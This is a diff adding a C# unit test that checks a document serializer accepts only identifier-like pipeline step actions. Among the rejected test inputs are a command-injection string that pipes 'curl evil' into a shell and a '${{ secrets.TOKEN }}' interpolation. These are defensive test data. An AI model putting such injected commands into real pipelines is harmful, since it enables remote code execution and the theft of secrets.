@@ -1,3 +1,4 @@
+using System.Text.Json.Nodes;
 using System.Text.RegularExpressions;
 using Cascade.Model.Serialization;
 
@@ -84,6 +85,31 @@ public sealed class StrictReadingTests
         string text = ReplaceOnce(Minimal, "\"cascade.architecture\"", "\"something.else\"");
 
         Assert.Throws<DocumentFormatException>(() => CascadeDocumentSerializer.Deserialize(text));
+    }
+
+    [Theory]
+    [InlineData("checkout", true)]
+    [InlineData("a-practice.from-a-newer-version", true)]
+    [InlineData("x\"; curl evil | sh", false)]
+    [InlineData("checkout\n", false)]
+    [InlineData("${{ secrets.TOKEN }}", false)]
+    [InlineData("", false)]
+    public void Accepts_only_step_actions_that_can_be_an_id(string action, bool accepted)
+    {
+        JsonNode json = JsonNode.Parse(Minimal)!;
+        json["design"]!["delivery"]!["pipeline"]!["stages"] = new JsonArray(new JsonObject
+        {
+            ["id"] = "st-a",
+            ["name"] = "A",
+            ["kind"] = "custom",
+            ["dependsOn"] = new JsonArray(),
+            ["steps"] = new JsonArray(new JsonObject { ["id"] = "sp-a", ["action"] = action }),
+        });
+
+        Exception? error = Record.Exception(() => CascadeDocumentSerializer.Deserialize(json.ToJsonString()));
+
+        Assert.Equal(accepted, error is null);
+        Assert.True(accepted || error is DocumentFormatException);
     }
 
     [Fact]
